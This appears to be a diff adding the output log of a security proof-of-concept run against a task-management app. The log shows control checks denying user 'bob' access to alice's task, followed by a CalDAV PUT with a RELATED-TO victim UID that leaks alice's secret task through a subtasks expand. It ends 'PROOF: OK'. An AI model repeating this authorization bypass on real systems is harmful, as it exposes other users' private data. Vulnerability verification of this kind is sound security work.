@@ -1,0 +1,11 @@
+exit code 0
+[*] alice task id=1 uid=2b5d5936-04ad-4d73-ba04-7a8cfd5ec579 (project 3)
+[control] REST GET alice task as bob: 403
+[control] CalDAV GET (advisory path, fixed) as bob: 404
+[control] CalDAV GET via alice project as bob: 404
+[control] REST create relation to alice task as bob: 403
+[control] bob list with expand=subtasks before attack: 200 contains secret: False
+[gap] CalDAV PUT with RELATED-TO victim uid: 201
+[gap] bob list with expand=subtasks: 200
+[gap] leaked task: {"id": 1, "title": "SECRET-12d264294e724bd09db8ef7fa66622f9", "description": "salary 500k", "project_id": 3}
+PROOF: OK
